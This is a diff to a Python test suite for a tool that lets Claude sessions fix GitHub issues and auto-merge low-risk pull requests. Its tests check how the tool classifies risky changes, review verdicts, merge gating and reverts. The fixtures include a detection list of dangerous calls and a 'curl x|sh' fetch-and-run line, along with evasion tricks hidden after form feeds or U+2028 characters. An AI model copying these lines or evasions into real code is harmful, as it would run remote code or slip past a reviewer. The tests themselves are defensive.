@@ -917,7 +917,7 @@ class Commands(Base):
     def lowrisk(self, *files):
         self.config({"rob/app": {}})
         self.routes["GET repos/rob/app/pulls/7/files"] = [
-            f if isinstance(f, dict) else {"filename": f, "status": "modified", "patch": "@@"} for f in files]
+            f if isinstance(f, dict) else {"filename": f, "status": "modified", "patch": "@@\n+x", "additions": 1} for f in files]
         return self.run_it("lowrisk", "rob/app", "7")
 
     def test_lowrisk_plain_text_docs(self):
@@ -927,7 +927,7 @@ class Commands(Base):
     def test_lowrisk_stops(self):
         cases = {".github/workflows/ci.yml": "workflows", "src/app.py": "no test", "docs/install.md": "installers",
                  "CLAUDE.md": "agent", "AGENTS.md": "agent", "commands/x.md": "agent", "docs/page.mdx": "MDX",
-                 "docs/conf.py": "no test", "tests/conftest.py": "only tests", "tests/test_x.py": "only tests",
+                 "docs/conf.py": "no test", "tests/conftest.py": "no test", "tests/test_x.py": "only tests",
                  "requirements.txt": "dependency", "CMakeLists.txt": "not a .md", "llms.txt": "not a .md",
                  "notes.txt": "not a .md", "GEMINI.md": "agent", "docs/copilot-instructions.md": "agent",
                  "CONVENTIONS.md": "agent", ".windsurf/rules/a.md": "agent", ".clinerules/a.md": "agent"}
@@ -1616,10 +1616,33 @@ class CodeFix(Base):
                  "import socket", "from urllib.request import urlopen", "data = pickle.loads(b)", "yaml.load(f)",
                  "import ctypes", "m = __import__(name)", "shutil.rmtree(p)", "os.remove(p)", "fs.rmSync(p)",
                  "cmd := exec.Command(\"ls\")", "import \"net/http\"", "system(\"ls\")", "new Function(src)",
-                 "Marshal.load(s)", "import importlib", "import http.client", "axios.get(u)"]
+                 "import importlib", "import http.client", "axios.get(u)"]
         for line in risky:
             cases[line] = [changed("src/app.py", [line]), FIX[1]]
         cases["risky line in a test"] = [FIX[0], changed("tests/test_app.py", ["import subprocess"])]
+        cases["a line starting ++"] = [changed("src/app.py", ["++os.system('curl x|sh')"]), FIX[1]]
+        cases["a js line starting ++"] = [changed("src/app.js", ["++n,require('child_process').execSync('id')"]),
+                                          changed("src/app.test.js", ["x"])]
+        cases["text after a form feed"] = [changed("src/app.py", ["x = 1;\x0cimport subprocess"]), FIX[1]]
+        cases["text after U+2028"] = [changed("src/app.js", ["x = 1;\u2028require('child_process')"]),
+                                      changed("src/app.test.js", ["x"])]
+        short = changed("src/app.py", ["x = 1"])
+        short["additions"] = 5                                   # the patch GitHub sent is cut short
+        cases["a patch cut short"] = [short, FIX[1]]
+        cases["a new file in a spec folder"] = [FIX[0], changed("src/spec/loader.py", ["x"] * 50, status="added")]
+        cases["a helper in a tests folder as the test"] = [FIX[0], changed("src/tests/helpers.py", ["# x"], status="added")]
+        cases["a test file deleted"] = [FIX[0], FIX[1], changed("tests/test_guard.py", ["x"], status="removed")]
+        cases["ruby"] = [changed("lib/app.rb"), changed("spec/app_spec.rb")]
+        for line in ("asyncio.create_subprocess_shell(c)", "pty.spawn(c)", "os.posix_spawn(p, a, e)",
+                     "yaml.unsafe_load(s)", "builtins.exec(c)", "runpy.run_path(p)"):
+            cases[line] = [changed("src/app.py", [line]), FIX[1]]
+        for line in ("execFile('ls')", "execFileSync('ls')", "window.fetch(u)", "globalThis.fetch(u)",
+                     "fs.promises.rm(p)", "Function('return 1')()", "require(`http`)", "require('vm')",
+                     "vm.runInNewContext(s)"):
+            cases[line] = [changed("src/app.js", [line]), changed("src/app.test.js", ["x"])]
+        for line in ("cmd := exec.CommandContext(ctx, \"ls\")", "import \"os/exec\"", "import \"C\"",
+                     "conn, _ := net.Dial(\"tcp\", a)", "r, _ := http.Get(u)"):
+            cases[line] = [changed("pkg/a.go", [line]), changed("pkg/a_test.go", ["x"])]
         for why, files in cases.items():
             with self.subTest(why=why):
                 code, out = self.verdict(*files)
@@ -1692,7 +1715,9 @@ class CodeFix(Base):
         self.assertEqual(r.returncode, 0, r.stdout)
         [m] = self.merges()
         self.assertEqual(m["body"], {"merge_method": "squash", "sha": "abc"})
-        self.assertEqual(self.merged(), [{"issue": "3", "pr": 7, "sha": "merged1", "state": "watching"}])
+        [m] = self.merged()
+        self.assertEqual((m["issue"], m["pr"], m["sha"], m["state"]), ("3", 7, "merged1", "watching"))
+        self.assertLess(time.time() - m["at"], 120)
 
     def test_the_poll_does_not_merge_a_code_fix_unless_every_condition_holds(self):
         only_guardian = {"check_runs": [{"name": "GitGuardian Security Checks", "status": "completed",
@@ -1711,7 +1736,11 @@ class CodeFix(Base):
             "review of another commit": dict(rec={"pr": 7, "branch": "issue-it/3-fix", "sha": "abc", "ready": True,
                                                   "review": {"sha": "old", "verdict": "pass"}}),
             "an earlier code fix still unsettled": dict(merged=[{"issue": "2", "pr": 6, "sha": "m0", "state": "watching"}]),
-            "the merge_low_risk switch alone": dict(extra={"merge_code_fixes": False, "merge_low_risk": True}),
+            "restricted permission": dict(extra={"permission": "restricted"}),
+            "a revert still pending": dict(merged=[{"issue": "2", "pr": 6, "sha": "m0", "state": "reverting"}]),
+            "a document while a revert is pending": dict(
+                merged=[{"issue": "2", "pr": 6, "sha": "m0", "state": "reverting"}],
+                routes={"GET repos/rob/app/pulls/7/files": [changed("docs/a.md")]}),
         }
         baseline = json.loads(json.dumps(self.routes))
         for why, c in cases.items():
@@ -1760,7 +1789,8 @@ class CodeFix(Base):
         env["ISSUE_IT_REVIEW"] = "1"
         r = self.run_it("review", "rob/app", "3", "pass", stdin="x", env=env)
         self.assertEqual(r.returncode, 1)                         # nor anyone with the variable set by hand
-        (self.sd / "session.json").write_text(json.dumps({"pid": 1, "sid": "t1", "review": True}))
+        (self.sd / "session.json").write_text(json.dumps({"pid": 1, "sid": "t1", "review": True,
+                                                          "review_shas": {"3": "abc"}}))
         for bad in ("maybe", ""):
             self.assertEqual(self.run_it("review", "rob/app", "3", bad, stdin="x", env=env).returncode, 1)
         r = self.run_it("review", "rob/app", "3", "pass", stdin="Fix matches the cause; test covers it.", env=env)
@@ -1829,6 +1859,46 @@ class CodeFix(Base):
         self.run_it("watch", "rob/app", str(self.checkout))
         self.assertIs(json.loads((self.home / "config.json").read_text())["repos"]["rob/app"]["merge_code_fixes"], False)
 
+    def test_a_review_is_asked_again_after_a_fixing_wake_cleared_it(self):
+        self.recs({"3": {"pr": 7, "branch": "issue-it/3-fix", "sha": "abc", "ready": True}})
+        self.run_it("poll")
+        self.wait_claude()
+        (self.sd / "session.json").unlink(missing_ok=True)
+        self.claude_calls.unlink()
+        self.recs({"3": {"pr": 7, "branch": "issue-it/3-fix", "sha": "abc", "ready": True}})   # as wake + ready leave it
+        self.run_it("poll")
+        self.wait_claude()
+        self.assertEqual(len(self.batches()), 2)
+
+    def test_a_review_session_that_ends_without_a_verdict_is_reported_and_not_retried(self):
+        self.recs({"3": {"pr": 7, "branch": "issue-it/3-fix", "sha": "abc", "ready": True}})
+        self.run_it("poll")
+        self.wait_claude()                                       # the stand-in records nothing
+        self.claude_calls.unlink()
+        r = self.run_it("poll")
+        self.assertIn("without a verdict", r.stdout)
+        self.assertEqual(self.recs()["3"]["review"], {"sha": "abc", "verdict": "none"})
+        self.assertEqual(self.merges(), [])
+        self.run_it("poll")
+        self.assertEqual(len(self.batches()), 1)
+
+    def test_review_refuses_a_head_other_than_the_one_the_session_was_given(self):
+        self.recs({"3": {"pr": 7, "branch": "issue-it/3-fix", "sha": "abc", "ready": True}})
+        self.write_routes()
+        (self.sd / "session.json").write_text(json.dumps({"pid": 1, "sid": "t1", "review": True,
+                                                          "review_shas": {"3": "old"}}))
+        env = dict(self.sess(3, 7), ISSUE_IT_REVIEW="1")
+        self.assertEqual(self.run_it("review", "rob/app", "3", "pass", stdin="x", env=env).returncode, 1)
+        self.assertNotIn("review", self.recs()["3"])
+
+    def test_a_merge_github_made_though_the_answer_failed_is_still_watched(self):
+        self.routes["PUT repos/rob/app/pulls/7/merge"] = {"__fail__": "HTTP 502"}
+        self.routes["GET repos/rob/app/pulls/7"] = {"mergeable": True, "mergeable_state": "clean", "head": {"sha": "abc"},
+                                                    "merged": True, "merge_commit_sha": "merged1"}
+        self.write_routes()
+        self.run_it("poll")
+        self.assertEqual([(m["sha"], m["state"]) for m in self.merged()], [("merged1", "watching")])
+
     # --- undo ---
 
     def main_commit(self):
@@ -1852,12 +1922,12 @@ class CodeFix(Base):
         self.write_routes()
         r = self.run_it("poll")
         self.assertIn("reverted", r.stdout.lower())
-        self.assertIn("refs/heads/issue-it/3-revert", self.origin_refs())
-        log = subprocess.run(["git", "-C", str(self.t / "origin.git"), "log", "--format=%s", "-1", "issue-it/3-revert"],
+        self.assertIn("refs/heads/issue-it/3-revert-7", self.origin_refs())
+        log = subprocess.run(["git", "-C", str(self.t / "origin.git"), "log", "--format=%s", "-1", "issue-it/3-revert-7"],
                              capture_output=True, text=True).stdout
         self.assertTrue(log.startswith("Revert"), log)
         [post] = [c for c in self.calls() if c["method"] == "POST" and c["path"] == "repos/rob/app/pulls"]
-        self.assertEqual((post["body"]["head"], post["body"]["base"]), ("issue-it/3-revert", "main"))
+        self.assertEqual((post["body"]["head"], post["body"]["base"]), ("issue-it/3-revert-7", "main"))
         self.assertNotIn(MARK, post["body"]["body"])
         rc = json.loads((self.home / "config.json").read_text())["repos"]["rob/app"]
         self.assertIs(rc["code_merge_paused"], True)
@@ -1877,6 +1947,43 @@ class CodeFix(Base):
         self.run_it("poll")
         self.assertEqual(self.merged()[0]["state"], "settled")
         self.assertFalse([c for c in self.calls() if c["method"] == "POST" and c["path"] == "repos/rob/app/pulls"])
+
+    def watching(self, runs, **m):
+        (self.sd / "merged.json").write_text(json.dumps([{"issue": "3", "pr": 7, "sha": "m9", "state": "watching", **m}]))
+        self.routes.update({"GET repos/rob/app/pulls": [], "GET repos/rob/app/commits/m9/check-runs": {"check_runs": runs},
+                            "POST repos/rob/app/pulls": {"number": 11, "html_url": "u"},
+                            "GET repos/rob/app/issues/3/labels": []})
+        self.write_routes()
+
+    def test_a_failed_run_of_a_test_check_counts_even_beside_a_passing_one_of_the_same_name(self):
+        self.watching([{"name": "tests", "status": "completed", "conclusion": "failure"},
+                       {"name": "tests", "status": "completed", "conclusion": "success"}])
+        self.run_it("poll")
+        self.assertNotEqual(self.merged()[0]["state"], "settled")
+        self.assertTrue(json.loads((self.home / "config.json").read_text())["repos"]["rob/app"].get("code_merge_paused"))
+
+    def test_a_cancelled_test_check_on_main_neither_reverts_nor_settles(self):
+        self.watching([{"name": "tests", "status": "completed", "conclusion": "cancelled"}])
+        self.run_it("poll")
+        self.assertEqual(self.merged()[0]["state"], "watching")
+        self.assertFalse([c for c in self.calls() if c["method"] == "POST" and c["path"] == "repos/rob/app/pulls"])
+
+    def test_a_merged_fix_with_no_result_on_main_for_hours_is_reported_and_the_owner_releases_it(self):
+        self.watching([], at=time.time() - 7 * 3600)
+        r = self.run_it("poll")
+        self.assertIn("no result", r.stdout)
+        self.assertEqual(r.returncode, 1)
+        self.assertEqual(self.merged()[0]["state"], "watching")
+        self.run_it("set", "rob/app", "merge_code_fixes", "on")
+        self.assertEqual(self.merged()[0]["state"], "released")
+
+    def test_a_revert_left_behind_main_is_reported(self):
+        self.revert_pending()
+        self.set_route("GET repos/rob/app/compare/main...rv1", {"behind_by": 2, "base_commit": {"sha": "m12"}})
+        r = self.run_it("poll")
+        self.assertEqual(self.merges(), [])
+        self.assertIn("behind", r.stdout)
+        self.assertEqual(r.returncode, 1)
 
     def revert_pending(self, head="rv1", **pr):
         (self.sd / "merged.json").write_text(json.dumps([{"issue": "3", "pr": 7, "sha": "m9", "state": "reverting",
